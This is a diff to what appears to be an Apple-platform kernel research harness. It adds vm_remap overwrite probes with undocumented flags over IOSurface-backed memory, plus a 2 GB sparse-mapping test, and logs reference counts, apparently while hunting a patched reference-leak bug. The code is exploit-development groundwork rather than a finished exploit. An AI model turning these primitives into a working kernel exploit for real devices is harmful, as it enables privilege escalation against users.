@@ -2184,8 +2184,9 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
             kern_return_t anonOvw1Kr = (kern_return_t)0xdead, anonOvw16Kr = (kern_return_t)0xdead;
             kern_return_t rmSrcKr = (kern_return_t)0xdead, rmSrc40Kr = (kern_return_t)0xdead, f49Kr = (kern_return_t)0xdead;
             kern_return_t rmSrcCpKr = (kern_return_t)0xdead, rmSrc40CpKr = (kern_return_t)0xdead;
+            kern_return_t rmBigAllocKr = (kern_return_t)0xdead, rmBigOvwKr = (kern_return_t)0xdead;
             uint32_t refPre = 0, refPostPerm = 0, refPostRlim = 0, refRm1 = 0, refRm16 = 0;
-            uint32_t rmDstRefPre = 0, rmDstRefPost = 0;
+            uint32_t rmDstRefPre = 0, rmDstRefPost = 0, rmBigRefPre = 0, rmBigRefPost = 0;
             uint32_t anonRefPre = 0, anonRef1 = 0, anonRef16 = 0;
             int rlimRc = -1, rlimErr = 0;
             if (leakSurf) {
@@ -2291,7 +2292,17 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
                                 }
                                 vm_deallocate(mach_task_self(), anonSrc, vrSz * 2);
                             }
-                            // Probe rmTarget as source (bit22 set) with copy=FALSE and copy=TRUE over IOSurface-backed rmDst
+                            // Probe fresh untouched RESILIENT_MEDIA (0x40) mapping rmFresh as source over IOSurface-backed rmDst
+                            vm_address_t rmFreshRaw = 0, rmFresh = 0;
+                            if (vm_allocate(mach_task_self(), &rmFreshRaw, vrSz * 2, VM_FLAGS_ANYWHERE) == KERN_SUCCESS && rmFreshRaw) {
+                                vm_prot_t rfC = 0, rfM = 0;
+                                if (vm_remap(mach_task_self(), &rmFresh, vrSz * 2, 0, VM_FLAGS_ANYWHERE | 0x40 /* RESILIENT_MEDIA */,
+                                             mach_task_self(), rmFreshRaw, TRUE, &rfC, &rfM, VM_INHERIT_NONE) == KERN_SUCCESS && rmFresh) {
+                                    *(volatile uint8_t *)rmFresh = 0x24;
+                                    *(volatile uint8_t *)(rmFresh + vrSz) = 0x25;
+                                }
+                            }
+                            vm_address_t rmSrcUse = rmFresh ? rmFresh : rmTarget;
                             vm_address_t rmDst = 0;
                             vm_prot_t dC = 0, dM = 0;
                             if (vm_remap(mach_task_self(), &rmDst, vrSz * 2, 0, VM_FLAGS_ANYWHERE,
@@ -2303,19 +2314,19 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
                                 }
                                 vm_address_t dT = rmDst;
                                 rmSrcKr = vm_remap(mach_task_self(), &dT, vrSz * 2, 0, VM_FLAGS_FIXED | 0x4000,
-                                                   mach_task_self(), rmTarget, FALSE, &dC, &dM, VM_INHERIT_NONE);
+                                                   mach_task_self(), rmSrcUse, FALSE, &dC, &dM, VM_INHERIT_NONE);
                                 dT = rmDst;
                                 rmSrc40Kr = vm_remap(mach_task_self(), &dT, vrSz * 2, 0, VM_FLAGS_FIXED | 0x4000 | 0x40,
-                                                     mach_task_self(), rmTarget, FALSE, &dC, &dM, VM_INHERIT_NONE);
+                                                     mach_task_self(), rmSrcUse, FALSE, &dC, &dM, VM_INHERIT_NONE);
                                 dT = rmDst;
                                 f49Kr = vm_remap(mach_task_self(), &dT, vrSz * 2, 0, 0x4049,
                                                  mach_task_self(), lSrc, FALSE, &dC, &dM, VM_INHERIT_NONE);
                                 dT = rmDst;
                                 rmSrcCpKr = vm_remap(mach_task_self(), &dT, vrSz * 2, 0, VM_FLAGS_FIXED | 0x4000,
-                                                     mach_task_self(), rmTarget, TRUE, &dC, &dM, VM_INHERIT_NONE);
+                                                     mach_task_self(), rmSrcUse, TRUE, &dC, &dM, VM_INHERIT_NONE);
                                 dT = rmDst;
                                 rmSrc40CpKr = vm_remap(mach_task_self(), &dT, vrSz * 2, 0, VM_FLAGS_FIXED | 0x4000 | 0x40,
-                                                       mach_task_self(), rmTarget, TRUE, &dC, &dM, VM_INHERIT_NONE);
+                                                       mach_task_self(), rmSrcUse, TRUE, &dC, &dM, VM_INHERIT_NONE);
                                 ra0 = lSrc; rs0 = 0; rc0 = VM_REGION_EXTENDED_INFO_COUNT; ro0 = MACH_PORT_NULL;
                                 if (vm_region_64(mach_task_self(), &ra0, &rs0, VM_REGION_EXTENDED_INFO, (vm_region_info_t)&rei0, &rc0, &ro0) == KERN_SUCCESS) {
                                     rmDstRefPost = rei0.ref_count;
@@ -2323,6 +2334,8 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
                                 }
                                 vm_deallocate(mach_task_self(), rmDst, vrSz * 2);
                             }
+                            if (rmFresh) vm_deallocate(mach_task_self(), rmFresh, vrSz * 2);
+                            if (rmFreshRaw) vm_deallocate(mach_task_self(), rmFreshRaw, vrSz * 2);
                             vm_deallocate(mach_task_self(), rmTarget, vrSz * 2);
                         }
                         // Also probe RESILIENT_CODESIGN (0x20) target overwrite
@@ -2367,6 +2380,36 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
                         }
                         vm_deallocate(mach_task_self(), rDst, vrSz);
                     }
+                    // Probe >= 2GB (0x80000000) untouched sparse remap overwrite over IOSurface-backed head pages (27.0.1 helper_4608 KERN_NO_SPACE cleanup diff)
+                    vm_size_t bigSz = (vm_size_t)0x80000000ULL;
+                    vm_address_t rmBigSrc = 0, rmBigDst = 0;
+                    rmBigAllocKr = vm_allocate(mach_task_self(), &rmBigSrc, bigSz, VM_FLAGS_ANYWHERE);
+                    if (rmBigAllocKr == KERN_SUCCESS && rmBigSrc) {
+                        kern_return_t dstKr = vm_allocate(mach_task_self(), &rmBigDst, bigSz, VM_FLAGS_ANYWHERE);
+                        if (dstKr == KERN_SUCCESS && rmBigDst) {
+                            vm_prot_t bC = 0, bM = 0;
+                            vm_address_t bHead = rmBigDst;
+                            vm_remap(mach_task_self(), &bHead, vrSz * 2, 0, VM_FLAGS_FIXED | 0x4000,
+                                     mach_task_self(), lSrc, FALSE, &bC, &bM, VM_INHERIT_NONE);
+                            ra0 = lSrc; rs0 = 0; rc0 = VM_REGION_EXTENDED_INFO_COUNT; ro0 = MACH_PORT_NULL;
+                            if (vm_region_64(mach_task_self(), &ra0, &rs0, VM_REGION_EXTENDED_INFO, (vm_region_info_t)&rei0, &rc0, &ro0) == KERN_SUCCESS) {
+                                rmBigRefPre = rei0.ref_count;
+                                if (ro0 != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), ro0);
+                            }
+                            vm_address_t bT = rmBigDst;
+                            rmBigOvwKr = vm_remap(mach_task_self(), &bT, bigSz, 0, VM_FLAGS_FIXED | 0x4000,
+                                                  mach_task_self(), rmBigSrc, FALSE, &bC, &bM, VM_INHERIT_NONE);
+                            vm_deallocate(mach_task_self(), rmBigDst, bigSz);
+                            ra0 = lSrc; rs0 = 0; rc0 = VM_REGION_EXTENDED_INFO_COUNT; ro0 = MACH_PORT_NULL;
+                            if (vm_region_64(mach_task_self(), &ra0, &rs0, VM_REGION_EXTENDED_INFO, (vm_region_info_t)&rei0, &rc0, &ro0) == KERN_SUCCESS) {
+                                rmBigRefPost = rei0.ref_count;
+                                if (ro0 != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), ro0);
+                            }
+                        } else {
+                            rmBigAllocKr = dstKr;
+                        }
+                        vm_deallocate(mach_task_self(), rmBigSrc, bigSz);
+                    }
                     vm_deallocate(mach_task_self(), lSrc, vrSz * 2);
                 }
                 CFRelease(leakSurf);
@@ -2374,11 +2417,12 @@ typedef kern_return_t (*KPVmMapFn)(vm_map_t target_task, vm_address_t *address, 
             struct statfs sfs;
             memset(&sfs, 0, sizeof(sfs));
             statfs(NSTemporaryDirectory().fileSystemRepresentation, &sfs);
-            [report appendFormat:@"  vm_remap_ovw_perm: perm=(alloc=0x%x,ovw=0x%x,ref=%u->%u) rlim=(rc=%d/%d,ovw=0x%x,ref->%u) resMed=(mk=0x%x,o1=0x%x,o16=0x%x,ref=%u->%u->%u) anon=(o1=0x%x,o16=0x%x,ref=%u->%u->%u) rmSrc=(0x%x,40=0x%x,49=0x%x,cp=0x%x,cp40=0x%x,ref=%u->%u) resCS=(mk=0x%x,ovw=0x%x) tmpfs=(%s)\n",
+            [report appendFormat:@"  vm_remap_ovw_perm: perm=(alloc=0x%x,ovw=0x%x,ref=%u->%u) rlim=(rc=%d/%d,ovw=0x%x,ref->%u) resMed=(mk=0x%x,o1=0x%x,o16=0x%x,ref=%u->%u->%u) anon=(o1=0x%x,o16=0x%x,ref=%u->%u->%u) rmSrc=(0x%x,40=0x%x,49=0x%x,cp=0x%x,cp40=0x%x,ref=%u->%u) rmBig=(ak=0x%x,ovw=0x%x,ref=%u->%u) resCS=(mk=0x%x,ovw=0x%x) tmpfs=(%s)\n",
              permAllocKr, permOvwKr, refPre, refPostPerm, rlimRc, rlimErr, rlimOvwKr, refPostRlim,
              rmMakeKr, rmOvw1Kr, rmOvw16Kr, refPre, refRm1, refRm16,
              anonOvw1Kr, anonOvw16Kr, anonRefPre, anonRef1, anonRef16,
              rmSrcKr, rmSrc40Kr, f49Kr, rmSrcCpKr, rmSrc40CpKr, rmDstRefPre, rmDstRefPost,
+             rmBigAllocKr, rmBigOvwKr, rmBigRefPre, rmBigRefPost,
              rcsMakeKr, rcsOvwKr, sfs.f_fstypename];
 
             vm_deallocate(mach_task_self(), vrSrc, vrSz);
